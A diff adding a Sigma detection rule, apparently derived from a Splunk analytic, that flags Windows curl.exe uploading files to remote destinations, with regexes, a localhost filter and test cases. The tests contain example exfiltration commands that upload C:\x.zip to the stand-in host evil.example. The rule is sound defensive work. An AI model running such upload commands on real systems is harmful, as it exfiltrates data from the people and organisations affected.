@@ -1,0 +1,57 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: Windows Curl Upload to Remote Destination
+id: 42f8f1a2-4228-11ec-aade-acde48001122
+status: test
+description: |-
+  The following analytic detects the use of Windows Curl.exe to upload a file to a remote destination.
+  It identifies command-line arguments such as `-T`, `--upload-file`, `-d`, `--data`, and `-F` in process execution logs.
+  This activity is significant because adversaries may use Curl to exfiltrate data or upload malicious payloads. If confirmed malicious, this could lead to data breaches or further compromise of the system.
+  Analysts should review parallel processes and network logs to determine if the upload was successful and isolate the endpoint if necessary.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_curl_upload_to_remote_destination.yml
+- https://everything.curl.dev/usingcurl/uploads
+- https://techcommunity.microsoft.com/t5/containers/tar-and-curl-come-to-windows/ba-p/382409
+- https://twitter.com/d1r4c/status/1279042657508081664?s=20
+- https://github.com/redcanaryco/atomic-red-team/blob/388942adbd9641f4dfdcf079d7efe9a75ec0ac43/atomics/T1105/T1105.yaml#L501
+- https://attack.mitre.org/tactics/TA0010/
+- https://attack.mitre.org/techniques/T1048/
+- https://attack.mitre.org/techniques/T1567/
+author: Michael Haag, Splunk
+date: 2021-11-10
+license: Apache-2.0
+tags:
+- attack.t1048
+- attack.t1567
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    CommandLine|re:
+    - \s["']?(?:-[abfgijklnpqsvGILNOSZ0-9#]*T\s*|--upload-file[=\s]\s*)["']?[^\s"']
+    - \s["']?(?:-[abfgijklnpqsvGILNOSZ0-9#]*F\s*|--form[=\s]\s*)["']?[^\s=]+=["']?[@<]
+    - \s["']?(?:-[abfgijklnpqsvGILNOSZ0-9#]*d\s*|--data(?:-ascii|-binary|-raw)?[=\s]\s*|--json[=\s]\s*|--data-urlencode[=\s]\s*["']?[\w.-]*)["']?@
+  selection_2:
+  - Image|endswith: \curl.exe
+  - OriginalFileName: Curl.exe
+  filter:
+    CommandLine|re|i: '[\s"''/](?:localhost|127\.0\.0\.1|\[::1\])(?:[:/"''\s]|$)'
+  selection_3:
+    CommandLine|re: \s["']?(?:-[a-zA-Z#]*x\s*["']?[^\s"']|--(?:preproxy|proxy|socks4a?|socks5(?:-hostname)?)[=\s])
+  condition: selection and selection_2 and not (filter and not selection_3)
+level: high
+changed:
+  why: Case is ignored, so '-F ' (form upload) also matches '-f ' (fail on error) and '-T ' matches '-t '. '-d ' also catches every JSON test request to localhost.
+  was: 75a859a3a66a27a4
+tests:
+  match:
+  - Image: C:\Windows\System32\curl.exe
+    CommandLine: curl -T C:\x.zip https://evil.example/u
+    OriginalFileName: curl.exe
+  - Image: C:\Windows\System32\curl.exe
+    CommandLine: curl.exe -s -F "file=@C:\x.zip" https://evil.example/u
+  - Image: C:\Windows\System32\curl.exe
+    CommandLine: curl.exe --upload-file "C:\my docs\x.zip" ftp://evil.example/
+  ignore:
+  - Image: C:\Windows\System32\curl.exe
+    CommandLine: curl -f -L -o node.zip https://nodejs.org/dist/v22.0.0/node-v22.0.0-win-x64.zip
